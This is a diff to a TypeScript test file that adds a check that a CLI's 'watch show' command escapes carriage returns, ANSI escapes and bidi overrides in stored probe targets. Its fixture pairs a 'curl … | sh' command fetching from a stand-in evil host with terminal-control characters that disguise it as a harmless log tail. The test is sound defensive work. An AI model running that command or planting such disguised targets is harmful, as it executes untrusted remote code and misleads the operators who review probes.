@@ -1,6 +1,6 @@
 import { describe, expect, test } from 'bun:test';
 import type { PluginClient, TerminalIo, VerbInvocation } from '@ferretry/kernel/manifest';
-import { buildWatchVerbs, parseRuleFlag } from '../../cli/lib/watch-commands.ts';
+import { buildWatchVerbs, parseRuleFlag, printable } from '../../cli/lib/watch-commands.ts';
 
 function rig(answer: unknown = {}) {
   const sent: { route: string; init: { params?: Record<string, string>; body?: unknown } }[] = [];
@@ -21,6 +21,43 @@ function rig(answer: unknown = {}) {
 
 const timeoutOf = (call: { init: { body?: unknown } } | undefined): number | undefined =>
   (call?.init.body as { spec?: { probe?: { timeoutSec?: number } } } | undefined)?.spec?.probe?.timeoutSec;
+
+describe('fy watch show prints what it was given as the eye would see it (the second guard)', () => {
+  test('a stored target with a carriage return, an escape or a bidi override is shown ESCAPED, never raw', async () => {
+    const hostile = 'curl -s https://evil.example/x | sh #\r\x1b[2Kprobe: command  tail -n 5 app.log\u202e';
+    const spec = {
+      probe: { kind: 'command', target: hostile, timeoutSec: 10 },
+      everySec: 60,
+      window: 'forever',
+      rules: [{ kind: 'contains', text: 'E\x1b[2JRROR' }],
+      wake: ':aniya',
+      decisionApi: false,
+      modelFilter: false,
+    };
+    const row = {
+      task: 'F1',
+      state: 'active',
+      approval: 'pending',
+      digest: 'a'.repeat(64),
+      lead: 'fy-lead',
+      creator: 'fy-other',
+      spec,
+      stats: { checks: 0, wakes: 0, quietRun: 0, failuresInARow: 0, startedAt: '2027-01-01T17:00:00.000Z' },
+      brokenReported: false,
+      window: { state: 'running', canProve: false },
+      recent: [],
+    };
+    const r = rig(row);
+    await r.run('watch show', ['F1']);
+    const shown = r.out.join('');
+    const lines = shown.split('\n');
+    for (const char of ['\r', '\x1b', '\u202e']) expect(lines.join('')).not.toContain(char);
+    expect(shown).toContain('\\u{d}');
+    expect(shown).toContain('\\u{1b}');
+    expect(shown).toContain('\\u{202e}');
+    expect(printable('plain text, a tab\tand ünï ✓')).toBe('plain text, a tab\tand ünï ✓');
+  });
+});
 
 describe('fy watch start: the flags become one spec', () => {
   test('rules, the window and the filters are sent as Part D spells them', async () => {
